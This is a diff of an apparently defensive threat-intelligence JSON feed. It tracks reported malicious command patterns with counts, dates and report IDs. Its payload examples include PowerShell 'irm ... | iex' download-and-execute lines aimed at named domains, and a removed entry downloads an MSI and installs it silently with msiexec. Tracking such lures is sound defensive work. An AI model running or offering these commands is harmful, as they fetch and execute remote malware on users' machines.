@@ -1,12 +1,11 @@
 [
   {
     "Pattern": "irm '<URL>'|iex;",
-    "DistinctPayloadCount": 86,
-    "ReportCount": 86,
-    "FirstSeen": "2026-11-24T20:34:48.651000+00:00",
+    "DistinctPayloadCount": 85,
+    "ReportCount": 85,
+    "FirstSeen": "2026-11-25T02:32:07.384000+00:00",
     "LastSeen": "2026-12-01T14:37:03.335000+00:00",
     "ReportIds": [
-      "cmwv5lbd80dk00nmlcqi5wclc",
       "cmwvictk00ep70nmlz5fj9rod",
       "cmww6dan60g7a0nml31wlxszd",
       "cmwwbwpru0j9h0nmlgq3fci7c",
@@ -178,8 +177,7 @@
       "irm 'codes-veri.beer/f56be45e46ee6638'|iex;",
       "irm 'codes-veri.beer/f875d107716de394'|iex;",
       "irm 'codes-veri.beer/ff9fd1f2d506d298'|iex;",
-      "irm 'img-codes-cloude[.]info/41d88dcc57a5f96c'|iex;",
-      "irm 'img-codes-cloude[.]info/783f029f67e20c9d'|iex;"
+      "irm 'img-codes-cloude[.]info/41d88dcc57a5f96c'|iex;"
     ]
   },
   {
@@ -359,9 +357,9 @@
   {
     "Pattern": "IRM <URL> | IEX",
     "DistinctPayloadCount": 9,
-    "ReportCount": 59,
+    "ReportCount": 60,
     "FirstSeen": "2026-11-24T22:32:49.589000+00:00",
-    "LastSeen": "2026-12-01T19:30:51.493000+00:00",
+    "LastSeen": "2026-12-01T20:14:05.802000+00:00",
     "ReportIds": [
       "cmwv9t2zk0eit0nmljfzv0sd0",
       "cmwvkqpwc0f2d0nmlhlwvocin",
@@ -421,7 +419,8 @@
       "cmx52bosg01ur0oml5vggjshu",
       "cmx52qc0901w20omluv45zmav",
       "cmx52uzy801zv0omlqp24qnn2",
-      "cmx53e179023h0oml0ookq0ug"
+      "cmx53e179023h0oml0ookq0ug",
+      "cmx54xmzs02590oml6t446qgg"
     ],
     "PayloadExamples": [
       "IRM gitlab[.]com/be1c-3b11c244d2b2/bc99-45b9-a035-f6af7c134dd7/-/raw/main/7F5-4410-9a93-F371ffdFaF84 | IEX",
@@ -702,19 +701,6 @@
     ],
     "PayloadExamples": [
       "$close_btn_html='<svg class=\"eae-close\" style=\"-webkit-mask-image: url('+m(t.pop_icon.value.url)+\"); mask-image: url(\"+m(t.pop_icon.value.url)+'); \"></svg>'):$close_btn_html='<i class=\"eae-close '+m(t.pop_icon.value)+'\"> </i>',e(x).eaePopup({type:\"inline\",midClick:!0,mainClass:\"eae-coupon-popup eae-popup  eae-cc-\"+S,closeMarkup:$close_btn_html,closeBtnInside:\"yes\"==t.btn_in_out,callbacks:{beforeOpen:function(){\"\"!=t.effect&&("
-    ]
-  },
-  {
-    "Pattern": "$f=\"$env:TEMP\\$([guid]::NewGuid().ToString('N').Substring(0,10)).msi\";iwr \"<URL>\" -OutFile $f -UseBasicParsing;cmd /c msiexec /i $f /qn;exit",
-    "DistinctPayloadCount": 1,
-    "ReportCount": 1,
-    "FirstSeen": "2026-11-24T20:34:31.079000+00:00",
-    "LastSeen": "2026-11-24T20:34:31.079000+00:00",
-    "ReportIds": [
-      "cmwv5kxqk0djg0nmlm8i882tp"
-    ],
-    "PayloadExamples": [
-      "$f=\"$env:TEMP\\$([guid]::NewGuid().ToString('N').Substring(0,10)).msi\";iwr \"https://undatepu[.]com/x\" -OutFile $f -UseBasicParsing;cmd /c msiexec /i $f /qn;exit"
     ]
   },
   {
